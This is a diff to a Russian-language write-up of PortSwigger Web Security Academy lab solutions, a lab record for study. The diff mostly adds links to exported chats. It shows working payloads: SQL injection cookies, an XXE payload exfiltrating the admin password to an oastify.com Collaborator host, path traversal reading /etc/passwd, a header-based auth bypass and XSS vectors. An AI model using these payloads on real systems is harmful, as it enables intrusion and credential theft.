@@ -4,6 +4,7 @@
 
 - **Полнота охвата:** **11 из 11 блоков** (`1.1`-`11.13`, **109 уникальных лабораторных работ**).
 - **Прогресс платформы (финальный контрольный уровень):** `35/64 Apprentice` + `66/175 Practitioner` + `8/40 Expert` = `109` закрытых лабораторных (`39%`).
+- **Индекс тематических чатов с решениями:** [exported_chats/README.md](./exported_chats/README.md)
 - **Полный каталог всех 31 тем и 273 лаб:** [PORTSWIGGER_ALL_273_LABS.md](./PORTSWIGGER_ALL_273_LABS.md)
 - **Инструкция по структуре папки и скрипту проверки:** [README.md](./README.md)
 - **Стартовый каркас проверок по темам:** [site_audit.py](./site_audit.py) + [audit_config.json](./audit_config.json)
@@ -11,11 +12,11 @@
 ---
 # Блоки 1-3: Раскрытие информации, SQL-инъекции, внедрение команд ОС
 
-Документ систематизирует все лабораторные работы PortSwigger Web Security Academy по Блокам 1-3 на основе отчетов (`report1`, `report3_paid`, `shpory`), скриншотов в `scratch/docx_media/`, экспортов чатов (ag_252c7dc1_main_walkthrough.md в нарезке `part_1.md`, `part_2.md`, `part_3.md`; ag_9f09e0fe_info_disclosure_writeups.md; ag_3d5f5385_info_disclosure_guide.md; ag_bbeca2be_sqli_cast_side_question.md; [PORTSWIGGER_ALL_273_LABS.md](./PORTSWIGGER_ALL_273_LABS.md); codex_2026-11-29_01a2266d_missing_labs_audit.md) и локальных скриптов в рабочей директории.
+Документ систематизирует все лабораторные работы PortSwigger Web Security Academy по Блокам 1-3 на основе отчетов (`report1`, `report3_paid`, `shpory`), скриншотов в `scratch/docx_media/`, экспортов чатов ([ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) в нарезке `part_1.md`, `part_2.md`, `part_3.md`; [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md); [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md); [ag_bbeca2be_sqli_cast_side_question.md](./exported_chats/ag_bbeca2be_sqli_cast_side_question.md); [artifact_portswigger_all_topics_and_labs.md](./exported_chats/artifact_portswigger_all_topics_and_labs.md); [codex_2026-11-29_01a2266d_missing_labs_audit.md](./exported_chats/codex_2026-11-29_01a2266d_missing_labs_audit.md)) и локальных скриптов в рабочей директории.
 
 Везде ниже явно разделены:
 - фактически наблюденные данные (зафиксированные в отчетах, скриншотах Burp Suite/браузера, переписке и локальных скриптах);
-- справочные примечания по PortSwigger (ag_3d5f5385_info_disclosure_guide.md, [PORTSWIGGER_ALL_273_LABS.md](./PORTSWIGGER_ALL_273_LABS.md)) в случаях, когда в отчете и на скриншоте отсутствует сам запрос или финальное значение.
+- справочные примечания по PortSwigger ([ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md), [artifact_portswigger_all_topics_and_labs.md](./exported_chats/artifact_portswigger_all_topics_and_labs.md)) в случаях, когда в отчете и на скриншоте отсутствует сам запрос или финальное значение.
 
 ---
 
@@ -49,7 +50,7 @@
   2. Наблюдение и запрос: при передаче нечисловой строки в браузере/запросе (на скриншоте `report1/image2.png` сервер обработал строку в неверной кодировке как `"ГђВ°"`) приложение вернуло статус `HTTP 500` и стектрейс `java.lang.NumberFormatException` для входной строки.
   3. Результат: в нижней части стектрейса (выделено на `report1/image2.png`) раскрыта версия фреймворка `Apache Struts 2 2.3.31`.
   4. Завершение (`part_1.md` `[0]-[5]`): через `Submit solution` отправлено значение `2 2.3.31` (изначальный ввод пользователя с префиксом `2 ` принят платформой; по формату PortSwigger требуется версия `2 2.3.31` / `2.3.31`). Статус - Solved.
-- **Источники:** `report1` (`[p77]-[p85]`, `image2.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[0]-[5]`), `shpory`, ag_9f09e0fe_info_disclosure_writeups.md (исходный запрос субагенту по 1.1-1.5), ag_3d5f5385_info_disclosure_guide.md.
+- **Источники:** `report1` (`[p77]-[p85]`, `image2.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[0]-[5]`), `shpory`, [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md) (исходный запрос субагенту по 1.1-1.5), [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md).
 
 ### 1.2 Раскрытие информации на странице отладки
 
@@ -66,7 +67,7 @@
   3. Выполнен переход на `GET /cgi-bin/phpinfo.php` (`report1/image4.png`, версия PHP `7.4.3-4`).
   4. В разделе `Environment` зафиксированы переменные: `SECRET_KEY` = `bps3dtdyztsjyb7rjzsia5vm3xebw2h6`, `SESSION` = `QP6bBUF0MgaiX96PBeIzSC4pXvdViOmO`, `REMOTE_HOST` = `193.23.219.232`.
   5. Значение `bps3dtdyztsjyb7rjzsia5vm3xebw2h6` отправлено через `Submit solution`. Статус - Solved.
-- **Источники:** `report1` (`[p86]-[p91]`, `image3.png`, `image4.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md`), `shpory`, ag_9f09e0fe_info_disclosure_writeups.md, ag_3d5f5385_info_disclosure_guide.md.
+- **Источники:** `report1` (`[p86]-[p91]`, `image3.png`, `image4.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md`), `shpory`, [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md), [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md).
 
 ### 1.3 Раскрытие исходного кода через файлы резервных копий
 
@@ -79,7 +80,7 @@
   2. Запрос `GET /backup` вернул листинг директории с файлом `ProductTemplate.java.bak`.
   3. Запрос `GET /backup/ProductTemplate.java.bak` (`report1/image5.png`, `part_1.md` `[10]-[11]`) раскрыл исходный код класса `ProductTemplate` с захардкоженными учетными данными PostgreSQL в вызове `ConnectionBuilder.from(...)`: пароль `"0fiex12ikjnoevisnvmc2f6ty4k5p8o9"`.
   4. Найденный пароль отправлен через `Submit solution`. Статус - Solved.
-- **Источники:** `report1` (`[p92]-[p97]`, `image5.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[10]-[11]`), `shpory`, ag_9f09e0fe_info_disclosure_writeups.md, ag_3d5f5385_info_disclosure_guide.md.
+- **Источники:** `report1` (`[p92]-[p97]`, `image5.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[10]-[11]`), `shpory`, [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md), [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md).
 
 ### 1.4 Обход аутентификации через раскрытие информации
 
@@ -103,7 +104,7 @@
      X-Custom-IP-Authorization: 127.0.0.1
      ```
   4. Наблюдаемый результат: ответ `HTTP/2 302 Found` с `Location: /admin` (`report1/image8.png`) и баннер `LAB Solved` (`report1/image9.png`).
-- **Источники:** `report1` (`[p98]-[p108]`, `image6.png`, `image7.png`, `image8.png`, `image9.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[12]-[18]`), `shpory`, ag_9f09e0fe_info_disclosure_writeups.md, ag_3d5f5385_info_disclosure_guide.md.
+- **Источники:** `report1` (`[p98]-[p108]`, `image6.png`, `image7.png`, `image8.png`, `image9.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[12]-[18]`), `shpory`, [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md), [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md).
 
 ### 1.5 Раскрытие информации в истории системы контроля версий Git
 
@@ -122,7 +123,7 @@
      - Первый коммит `99d9d77074cc6a9130f6eeaf8809dd1e6d54212b` (`Add skeleton admin panel`): файл `admin.conf` содержал `ADMIN_PASSWORD=gfyyc7d1hm8u8lztwv1n`, а `admin_panel.php` - заглушку `<?php echo 'TODO: build an amazing admin panel, but remember to check the password!'; ?>`.
      - Второй коммит `ac4454f4ae1f1ff3aab5180d631afaf18c0d453a` (`Remove admin password from config`): строка изменена с `-ADMIN_PASSWORD=gfyyc7d1hm8u8lztwv1n` на `+ADMIN_PASSWORD=env('ADMIN_PASSWORD')`.
   4. Выполнен вход под `administrator` с паролем `gfyyc7d1hm8u8lztwv1n` и удален пользователь `carlos` (`report1/image11.png` - `LAB Solved`).
-- **Источники:** `report1` (`[p109]-[p130]`, `image10.png`, `image11.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md`), dump_git.py, lab_repo/, `shpory`, ag_9f09e0fe_info_disclosure_writeups.md, ag_3d5f5385_info_disclosure_guide.md.
+- **Источники:** `report1` (`[p109]-[p130]`, `image10.png`, `image11.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md`), dump_git.py, lab_repo/, `shpory`, [ag_9f09e0fe_info_disclosure_writeups.md](./exported_chats/ag_9f09e0fe_info_disclosure_writeups.md), [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md).
 
 ---
 
@@ -383,7 +384,7 @@
        ```
        (Примечание: закрывающая кавычка в SQL отсечена в коде `solve_blind.py` именно как `='{c}` без хвостового `'--` / с автодополнением в запросе, при `if "Welcome back" in html:` символ фиксировался).
   3. Наблюдаемый результат (`part_1.md` `[102]-[105]`): скрипт восстановил 20-символьный пароль `vnketaae5do0ivgga5x2`. Выполнен вход под `administrator`. Статус - Solved (подтверждено счетчиком `report1/image32.png`).
-- **Источники:** `report1` (`[p187]-[p193]`, `image28.png`, `image29.png`, `image32.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[57]-[105]`), solve_blind.py.
+- **Источники:** `report1` (`[p187]-[p193]`, `image28.png`, `image29.png`, `image32.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[57]-[105]`), solve_blind.py.
 
 ### 2.13 Слепая SQL-инъекция с вызовом условных ошибок базы
 
@@ -402,7 +403,7 @@
        ```
      - Оракул истинности: перехват исключения HTTP с `code == 500` (ошибка Oracle `ORA-01476`).
   2. Наблюдаемый результат (`part_1.md` `[114]`): скрипт извлек пароль `bdqavfdt429wt3bpdrtu`. Выполнен вход под `administrator`. Статус - Solved (подтверждено счетчиком `report1/image32.png`).
-- **Источники:** `report1` (`[p194]-[p200]`, `image30.png`, `image32.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[82]-[87]`, `[106]-[114]`), solve_oracle_blind.py.
+- **Источники:** `report1` (`[p194]-[p200]`, `image30.png`, `image32.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[82]-[87]`, `[106]-[114]`), solve_oracle_blind.py.
 
 ### 2.14 SQL-инъекция с явным выводом ошибок базы данных
 
@@ -412,15 +413,15 @@
 - **Статус:** Решена в `report1` (без скриншота в `report1.docx`, подтверждено перепиской и счетчиком дашборда `image32.png`)
 - **Суть уязвимости и цель:** Ошибка приведения типа PostgreSQL (`CAST(... AS int)`) выводит в тексте исключения саму нечисловую строку, а на длину cookie `TrackingId` наложено ограничение. Цель - сократить подзапрос до лимита символов и получить пароль `administrator` в тексте ошибки.
 - **Решение и точный Payload:**
-  1. На стенде `0a4900ab034488ea814320ae00be004d.web-security-academy.net` (`part_1.md` `[115]-[127]`, ag_bbeca2be_sqli_cast_side_question.md) первоначальная попытка `TrackingId=' AND 1=CAST((SELECT password FROM users WHERE username='administrator') AS int)--` не сработала по трем причинам: отправка на WebSocket `/academyLabHeader` вместо `GET /`, усечение длинного payload на уровне приложения и порядок вычисления `AND` при невалидном первом операнде.
+  1. На стенде `0a4900ab034488ea814320ae00be004d.web-security-academy.net` (`part_1.md` `[115]-[127]`, [ag_bbeca2be_sqli_cast_side_question.md](./exported_chats/ag_bbeca2be_sqli_cast_side_question.md)) первоначальная попытка `TrackingId=' AND 1=CAST((SELECT password FROM users WHERE username='administrator') AS int)--` не сработала по трем причинам: отправка на WebSocket `/academyLabHeader` вместо `GET /`, усечение длинного payload на уровне приложения и порядок вычисления `AND` при невалидном первом операнде.
   2. Использован укороченный payload в `Cookie: TrackingId=...` на `GET /` (пустое/фиктивное значение перед кавычкой, чтобы не превысить лимит длины и дойти до `CAST`):
      ```http
      Cookie: TrackingId=' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--
      ```
-     (В пояснении ag_bbeca2be_sqli_cast_side_question.md также разобран эквивалентный вариант `TrackingId=x' OR 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`).
+     (В пояснении [ag_bbeca2be_sqli_cast_side_question.md](./exported_chats/ag_bbeca2be_sqli_cast_side_question.md) также разобран эквивалентный вариант `TrackingId=x' OR 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`).
   3. Наблюдаемый результат (`part_1.md` `[125]`): в тексте ответа PostgreSQL вывел ошибку `ERROR: invalid input syntax for type integer: "inqiq670p5xph14nhfcy"`.
   4. Выполнен вход под `administrator` с паролем `inqiq670p5xph14nhfcy`. Статус - Solved (подтверждено счетчиком `report1/image32.png`).
-- **Источники:** `report1` (`[p201]-[p205]`, `image32.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[115]-[127]`), ag_bbeca2be_sqli_cast_side_question.md.
+- **Источники:** `report1` (`[p201]-[p205]`, `image32.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[115]-[127]`), [ag_bbeca2be_sqli_cast_side_question.md](./exported_chats/ag_bbeca2be_sqli_cast_side_question.md).
 
 ### 2.15 Слепая SQL-инъекция с задержкой по времени
 
@@ -484,7 +485,7 @@
      Cookie: TrackingId='||EXTRACTVALUE(xmltype('<!DOCTYPE%20root%20[%20<!ENTITY%20%25%20remote%20SYSTEM%20"http://'||(SELECT%20password%20FROM%20users%20WHERE%20username='administrator')||'.bix37hx4so6al1f7vo8z1fmo2f86w9ky.oastify.com">%20%25remote%3B%20]>'),'/l')--
      ```
   4. Наблюдаемый результат: в Burp Collaborator зафиксирован DNS-запрос, в поддомене которого содержался пароль `administrator`, после чего выполнен вход в учетную запись администратора и получен статус `LAB Solved` (`report3_paid/image25.png`).
-- **Источники:** `report1` (`[p217]-[p218]`, `image32.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[154]-[162]`, `part_3.md` `[633]-[692]`), `report3_paid` (`[p162]-[p166]`, `image24.png`, `image25.png`, `image33.png`).
+- **Источники:** `report1` (`[p217]-[p218]`, `image32.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[154]-[162]`, `part_3.md` `[633]-[692]`), `report3_paid` (`[p162]-[p166]`, `image24.png`, `image25.png`, `image33.png`).
 
 ### 2.19 Обход фильтров SQL-инъекции через XML-кодирование сущностей (дубль в оглавлении `report1`)
 
@@ -492,7 +493,7 @@
 - **Разбор расхождения:**
   - Заголовок `2.19` в оглавлении `report1` относится к той же лабораторной `SQL injection with filter bypass via XML encoding`, которая уже решена и описана в пункте `2.3`.
   - В основном тексте `report1` под номером `2.19` фактически размещена пропущенная платная лабораторная `Blind SQL injection with out-of-band data exfiltration` (`report1/image32.png`), перенесенная затем в `report3_paid` под номер `2.18`.
-- **Источники:** `report1` (TOC `[p48]`, тело `[p217]-[p218]`, `image32.png`), ag_252c7dc1_main_walkthrough.md (`part_2.md` `[263]-[264]`), codex_2026-11-29_01a2266d_missing_labs_audit.md.
+- **Источники:** `report1` (TOC `[p48]`, тело `[p217]-[p218]`, `image32.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_2.md` `[263]-[264]`), [codex_2026-11-29_01a2266d_missing_labs_audit.md](./exported_chats/codex_2026-11-29_01a2266d_missing_labs_audit.md).
 
 ---
 
@@ -585,7 +586,7 @@
      peter-NBLgRI.betv8pbf6p10xo6nmf1py4jqwh28q1eq.oastify.com
      ```
   4. Строка `peter-NBLgRI` отправлена через `Submit solution`. Наблюдаемый результат (`report3_paid/image26.png`): баннер `LAB Solved`.
-- **Источники:** `report1` (`[p239]-[p240]`), `report3_paid` (`[p168]-[p170]`, `image26.png`), ag_252c7dc1_main_walkthrough.md (`part_1.md` `[195]-[198]`, `part_3.md` `[693]-[727]`), локальные файлы test_sleep.py, test_find.py, test_submit.py, check_lab.py, cookies.txt, dns_cookie.txt.
+- **Источники:** `report1` (`[p239]-[p240]`), `report3_paid` (`[p168]-[p170]`, `image26.png`), [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md) (`part_1.md` `[195]-[198]`, `part_3.md` `[693]-[727]`), локальные файлы test_sleep.py, test_find.py, test_submit.py, check_lab.py, cookies.txt, dns_cookie.txt.
 
 ---
 
@@ -616,16 +617,16 @@
 3. Финал `report3` / `report3_paid` (`report3_paid/image33.png`): общий прогресс доведен до `39%` (109 лабораторных), включая переснятые и закрытые `6.25` и `6.26`.
 
 ### Зафиксированные расхождения между отчетами, чатами и скриншотами
-- **4.6**: отсутствует в переписке ag_252c7dc1_main_walkthrough.md, но точный запрос и результат `200 OK` восстановлены по скриншоту `report1/image43.png` (ранняя шпаргалка по методу `%00.png`/`%00.jpg` также присутствовала в ag_3d5f5385_info_disclosure_guide.md).
+- **4.6**: отсутствует в переписке [ag_252c7dc1_main_walkthrough.md](./exported_chats/ag_252c7dc1_main_walkthrough.md), но точный запрос и результат `200 OK` восстановлены по скриншоту `report1/image43.png` (ранняя шпаргалка по методу `%00.png`/`%00.jpg` также присутствовала в [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md)).
 - **5.2 и 5.3**: в оглавлении `report1` (`[p69]`-`[p70]`) и переписке `part_1.md` (`[217]`-`[220]`) пункт `5.2` указан как обход каталога (`path traversal`), а `5.3` как подмена `Content-Type`. В основном тексте и скриншотах `report1` они поменяны местами: под `5.2` (`[p270]`-`[p275]`, `image46.png`-`image48.png`) приведена подмена `Content-Type` (совпадает с официальным порядком PortSwigger), а под `5.3` (`[p276]`-`[p279]`, `image49.png`) - загрузка на уровень выше через `filename`.
 - **5.4**: в тексте `report1` (`[p281]`) указаны искаженные имена `.hitachi` и `.php`, тогда как скриншоты `image50.png`-`image52.png` и чат `part_1.md` подтверждают загрузку `.htaccess` с `AddType application/x-httpd-php .xyz` и файла `1234.xyz`.
 - **5.7**: на скриншоте `report1/image57.png` видна вкладка `POST /my-account/avatar` с ответом `403 Forbidden` (при параллельной отправке группы в Burp Repeater), а фактическое получение секрета выполнил скрипт `race.py` из корня проекта.
-- **6.1-6.30 в `report1` и `report2`**: в `Word`-тексте многих пунктов Блока 6 угловые скобки `<...>` были потеряны при вставке или экспорте. Точные векторы восстановлены по `252c7dc1_parts/part_2.md`, ag_76a7cc57_xss_js_string_and_angular.md, ag_b2e2ed0b_dom_xss_jquery.md, codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md и codex_2026-11-13_01a1d636_xss_6_24_6_25.md. История разделения отчетов с `6.1` и исправления дубликата нумерации `6.3` зафиксирована в codex_2026-11-14_01a1d6f9_split_reports.md.
+- **6.1-6.30 в `report1` и `report2`**: в `Word`-тексте многих пунктов Блока 6 угловые скобки `<...>` были потеряны при вставке или экспорте. Точные векторы восстановлены по `252c7dc1_parts/part_2.md`, [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md), [ag_b2e2ed0b_dom_xss_jquery.md](./exported_chats/ag_b2e2ed0b_dom_xss_jquery.md), [codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md](./exported_chats/codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md) и [codex_2026-11-13_01a1d636_xss_6_24_6_25.md](./exported_chats/codex_2026-11-13_01a1d636_xss_6_24_6_25.md). История разделения отчетов с `6.1` и исправления дубликата нумерации `6.3` зафиксирована в [codex_2026-11-14_01a1d6f9_split_reports.md](./exported_chats/codex_2026-11-14_01a1d6f9_split_reports.md).
 - **6.3**: в `report1` и `report2` отсутствует отдельный скриншот баннера `Solved` для `6.3` (в `report1` перед `image61.png` стоит ошибочный заголовок `6.3`, хотя на `image61.png` и `report2/image4.png` изображена лабораторная `6.4`).
 - **6.25**: в `report2/image26.png` зафиксировано локальное всплывающее окно при статусе `LAB Not solved` и пометка `Не засчитывается`, однако счетчик `Expert` в `report2/image31.png` уже включает все 5 `Expert`-задач XSS, а в `part_3.md` (запись `[728]` от 2026-12-03) стенд уже открывался со статусом `Solved`. Повторно пройдена и задокументирована в `report3` / `report3_paid` (`image27.png`).
 - **6.26**: пропущена в `report1` и `report2` с пометкой `Платно` (требовался Burp Collaborator из Burp Suite Professional). Решена 2026-12-05 после оформления подписки Pro (`part_4.md`), отражена в `report3` / `report3_paid` (`image28.png`).
 - **6.29**: в основном тексте `report1` (`[p422]`-`[p424]`) и `report2` (`[p196]`-`[p198]`) автор по ошибке вставил дубликат описания от `6.27` (перехват паролей). При этом оглавление `report2` (`[p57]`) и скриншот `report2/image29.png` (`report1/image86.png`) однозначно относятся к `Reflected XSS protected by very strict CSP, with dangling markup attack`.
-- **Отсутствующие ссылки в [PORTSWIGGER_ALL_273_LABS.md](./PORTSWIGGER_ALL_273_LABS.md)**: пустые ссылки `[]()` из каталога полностью восстановлены по URL `referrer=` из `part_2.md` (`6.3`, `6.4`, `6.5`, `6.6`, `6.13`, `6.27`) и официальной структуре раздела XSS Web Security Academy (`6.16`, `6.20`, `6.22`).
+- **Отсутствующие ссылки в [artifact_portswigger_all_topics_and_labs.md](./exported_chats/artifact_portswigger_all_topics_and_labs.md)**: пустые ссылки `[]()` из каталога полностью восстановлены по URL `referrer=` из `part_2.md` (`6.3`, `6.4`, `6.5`, `6.6`, `6.13`, `6.27`) и официальной структуре раздела XSS Web Security Academy (`6.16`, `6.20`, `6.22`).
 
 ---
 
@@ -716,7 +717,7 @@
      GET /image?filename=../../../etc/passwd%00.png HTTP/2
      ```
   3. Наблюдаемый результат (`report1/image43.png`): ответ `HTTP/2 200 OK`, `Content-Type: image/png`, `Content-Length: 2316` с содержимым `/etc/passwd`.
-- **Источники:** `report1` (`[p66]`, `[p261]`-`[p263]`), скриншот `report1/image43.png`; справочный разбор методики от 2026-09-27 - ag_3d5f5385_info_disclosure_guide.md (также см. `PORTSWIGGER_BLOCK_1_GUIDE.md` для Блоков 4-5, пункты `4.1`-`4.6` и `5.1`-`5.6`).
+- **Источники:** `report1` (`[p66]`, `[p261]`-`[p263]`), скриншот `report1/image43.png`; справочный разбор методики от 2026-09-27 - [ag_3d5f5385_info_disclosure_guide.md](./exported_chats/ag_3d5f5385_info_disclosure_guide.md) (также см. `PORTSWIGGER_BLOCK_1_GUIDE.md` для Блоков 4-5, пункты `4.1`-`4.6` и `5.1`-`5.6`).
 
 ---
 
@@ -870,7 +871,7 @@
      <script>alert(1)</script>
      ```
   3. Наблюдаемый результат (`report2/image2.png`, `report1/image59.png`): баннер `Congratulations, you solved the lab!`. (`report2/image1.png` фиксирует стартовый дашборд блока: `10/61 Apprentice`, `28/173 Practitioner`, `1/39 Expert`, `14%`).
-- **Источники:** `report2` (`[p29]`, `[p83]`-`[p86]`), `report1` (`[p309]`-`[p312]`), скриншоты `report2/image1.png`, `report2/image2.png`, чаты `252c7dc1_parts/part_2.md` (`[265]`-`[266]`) и ag_680d7a3a_xss_html_context.md.
+- **Источники:** `report2` (`[p29]`, `[p83]`-`[p86]`), `report1` (`[p309]`-`[p312]`), скриншоты `report2/image1.png`, `report2/image2.png`, чаты `252c7dc1_parts/part_2.md` (`[265]`-`[266]`) и [ag_680d7a3a_xss_html_context.md](./exported_chats/ag_680d7a3a_xss_html_context.md).
 
 ### 6.2 Хранимый XSS в HTML без кодирования
 - **Официальное название и сложность:** `Stored XSS into HTML context with nothing encoded` (`APPRENTICE`)
@@ -955,7 +956,7 @@
      ```
   3. Выполнено `Store` и `Deliver exploit to victim`.
   4. Наблюдаемый результат (`report2/image7.png`, `report1/image64.png`): баннер `LAB Solved`.
-- **Источники:** `report2` (`[p35]`, `[p107]`-`[p109]`), `report1` (`[p333]`-`[p335]`), скриншот `report2/image7.png`, чаты `252c7dc1_parts/part_2.md` (`[290]`-`[293]`) и ag_b2e2ed0b_dom_xss_jquery.md.
+- **Источники:** `report2` (`[p35]`, `[p107]`-`[p109]`), `report1` (`[p333]`-`[p335]`), скриншот `report2/image7.png`, чаты `252c7dc1_parts/part_2.md` (`[290]`-`[293]`) и [ag_b2e2ed0b_dom_xss_jquery.md](./exported_chats/ag_b2e2ed0b_dom_xss_jquery.md).
 
 ### 6.8 DOM XSS в выражении AngularJS
 - **Официальное название и сложность:** `DOM XSS in AngularJS expression with angle brackets and double quotes HTML-encoded` (`PRACTITIONER`)
@@ -969,7 +970,7 @@
      {{$on.constructor('alert(1)')()}}
      ```
   3. Наблюдаемый результат (`report2/image8.png`, `report1/image65.png`): баннер `LAB Solved`.
-- **Источники:** `report2` (`[p36]`, `[p111]`-`[p113]`), `report1` (`[p337]`-`[p339]`), скриншот `report2/image8.png`, чаты `252c7dc1_parts/part_2.md` (`[294]`-`[295]`) и codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md (`[168]`).
+- **Источники:** `report2` (`[p36]`, `[p111]`-`[p113]`), `report1` (`[p337]`-`[p339]`), скриншот `report2/image8.png`, чаты `252c7dc1_parts/part_2.md` (`[294]`-`[295]`) и [codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md](./exported_chats/codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md) (`[168]`).
 
 ### 6.9 Отражённый DOM XSS
 - **Официальное название и сложность:** `Reflected DOM XSS` (`PRACTITIONER`)
@@ -1159,7 +1160,7 @@
      ';alert(1)//
      ```
   3. Наблюдаемый результат (`report2/image22.png`, `report1/image79.png`): баннер `LAB Solved`. (Примечание: в тексте отчета отмечено, что эта задача была пропущена ранее и решена на этапе `6.21`).
-- **Источники:** `report2` (`[p49]`, `[p164]`-`[p166]`), `report1` (`[p390]`-`[p392]`), скриншот `report2/image22.png`, чаты `252c7dc1_parts/part_2.md` (`[331]`-`[332]`) и ag_76a7cc57_xss_js_string_and_angular.md.
+- **Источники:** `report2` (`[p49]`, `[p164]`-`[p166]`), `report1` (`[p390]`-`[p392]`), скриншот `report2/image22.png`, чаты `252c7dc1_parts/part_2.md` (`[331]`-`[332]`) и [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md).
 
 ### 6.22 Хранимый XSS в onclick с экранированием одинарных кавычек
 - **Официальное название и сложность:** `Stored XSS into onclick event with angle brackets and double quotes HTML-encoded and single quotes and backslash escaped` (`PRACTITIONER`)
@@ -1173,7 +1174,7 @@
      http://foo?&apos;-alert(1)-&apos;
      ```
   3. Наблюдаемый результат (`report2/image23.png`, `report1/image80.png`): после клика по имени автора комментария выполнен `alert(1)`, баннер `LAB Solved`.
-- **Источники:** `report2` (`[p50]`, `[p168]`-`[p170]`), `report1` (`[p394]`-`[p396]`), скриншот `report2/image23.png`, чаты `252c7dc1_parts/part_2.md` (`[333]`-`[334]`) и codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md.
+- **Источники:** `report2` (`[p50]`, `[p168]`-`[p170]`), `report1` (`[p394]`-`[p396]`), скриншот `report2/image23.png`, чаты `252c7dc1_parts/part_2.md` (`[333]`-`[334]`) и [codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md](./exported_chats/codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md).
 
 ### 6.23 Отражённый XSS в шаблонной строке JavaScript
 - **Официальное название и сложность:** `Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped` (`PRACTITIONER`)
@@ -1187,7 +1188,7 @@
      ${alert(1)}
      ```
   3. Наблюдаемый результат (`report2/image24.png`, `report1/image81.png`): баннер `LAB Solved`.
-- **Источники:** `report2` (`[p51]`, `[p172]`-`[p174]`), `report1` (`[p398]`-`[p400]`), скриншот `report2/image24.png`, чаты `252c7dc1_parts/part_2.md` (`[335]`-`[336]`) и codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md.
+- **Источники:** `report2` (`[p51]`, `[p172]`-`[p174]`), `report1` (`[p398]`-`[p400]`), скриншот `report2/image24.png`, чаты `252c7dc1_parts/part_2.md` (`[335]`-`[336]`) и [codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md](./exported_chats/codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md).
 
 ### 6.24 Выход из песочницы AngularJS без строк
 - **Официальное название и сложность:** `Reflected XSS with AngularJS sandbox escape without strings` (`EXPERT`)
@@ -1201,7 +1202,7 @@
      /?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)=1
      ```
   3. Наблюдаемый результат (`report2/image25.png`, `report1/image82.png`): выведено `3 search results for {{value}}`, сработал `alert(1)`, баннер `LAB Solved`.
